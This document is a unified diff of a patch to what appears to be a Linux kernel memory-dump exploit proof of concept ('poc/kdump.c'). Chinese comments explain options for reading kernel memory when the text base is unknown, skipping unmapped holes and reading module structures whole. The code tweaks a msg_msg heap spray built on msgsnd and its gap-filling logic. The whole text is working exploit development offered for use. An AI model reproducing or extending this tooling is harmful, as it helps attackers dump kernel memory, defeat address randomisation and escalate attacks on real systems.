@@ -1,5 +1,17 @@
---- kdump.c	2026-12-26 16:19:58.662874964 +0800
-+++ kdump_lax.c	2026-12-26 16:24:21.032924534 +0800
+# 可选补丁：让 kdump.c 在"text 基址未知 / 段边界拿不到"的目标机上也能读。
+#
+# 新增环境变量：
+#   LAX=1         跳过 marker 校验，改用 SPRAY_BASE 指定的、已知映射的地址作 spray 锚点
+#   SPRAY_BASE=x  上述锚点（例：直接映射的 0xffff800001000000，内容应为 startup_64）
+#   GAP_SKIP=1    读到无映射/失败的空洞时跳过继续，而不是中断整轮
+#   GAP_FILL=0xcc 空洞填充字节（默认 0xcc）
+#
+# 代价：读未映射页会触发 oops 并 SIGKILL 当前进程（每次 +2 条 oops），
+#       所以不要用来盲扫 vmalloc；小块读（8/0x20/0x40）会串字段，
+#       读 struct module 这类结构体请一次整块读 0x4c0 字节。
+#
+--- a/poc/kdump.c
++++ b/poc/kdump.c
 @@ -272,10 +272,12 @@
  }
  
@@ -23,7 +35,29 @@
          c->ok = 1;
  }
  
-@@ -1557,9 +1560,11 @@
+@@ -308,8 +311,9 @@
+     struct round_ctx *c = arg;
+     int s = stream_of_handle(handle);
+     if (s < 0 || !c->active[s] || c->seen[s]) return;
+-    c->seen[s] = 1;
++    /* empty read (first byte NUL / unmapped): NOT progress, must fall through to gap-skip */
+     if (nlen <= 0) { c->badlen[s]++; return; }
++    c->seen[s] = 1;
+     uint64_t t = c->target[s];
+     if (t < c->dump_base) return;
+     uint64_t off = t - c->dump_base;
+@@ -867,7 +871,9 @@
+                                         sg->name, (unsigned long long)target[s],
+                                         (unsigned long long)skip, (unsigned long long)rem);
+                                 uint64_t off = target[s] - sg->addr;
+-                                memset(sg->buf + off, 0xcc, (size_t)skip);
++                                const char *gf = getenv("GAP_FILL");
++                                uint8_t fv = gf ? (uint8_t)strtoul(gf, NULL, 0) : 0xcc;
++                                memset(sg->buf + off, fv, (size_t)skip);
+                                 sg->missing += skip;
+                                 target[s] += skip;
+                             }
+@@ -1557,9 +1563,11 @@
  int main(void) {
      setbuf(stdout, NULL); setbuf(stderr, NULL);
      select_markers();
@@ -35,7 +69,7 @@
      const char *ksyms_file = getenv("KALLSYMS_FILE");
      const char *ranges = getenv("RANGES");
      const char *sections = getenv("SECTIONS");
-@@ -1771,7 +1776,7 @@
+@@ -1771,7 +1779,7 @@
      int last_mapped = 0;
      while (sprayed < MAX_SPRAY && mapped < K) {
          int id = sprayed;
@@ -44,7 +78,7 @@
          msg_make_ptr(&m, id + 1, mptr);
          if (msgsnd(qid, &m, MSG_TEXT_SZ, 0) < 0) err(1, "msgsnd spray %d", id);
          sprayed++;
-@@ -1794,7 +1799,7 @@
+@@ -1794,7 +1802,7 @@
          int ok = 0;
          for (int t = 0; t < 8 && base + t < g_nmarkers; t++) {
              int vid = base + t;
@@ -53,7 +87,7 @@
              msg_update(qid, stream_mid[i], vptr);
              struct verify_ctx vc = { .handle = g_handles[i],
                                       .s = g_markers[vid].s,
-@@ -1816,7 +1821,7 @@
+@@ -1816,7 +1824,7 @@
      if (!nworking) errx(1, "no updatable streams in current slab");
  
      g_working = working; g_stream_mid = stream_mid; g_nworking = nworking;
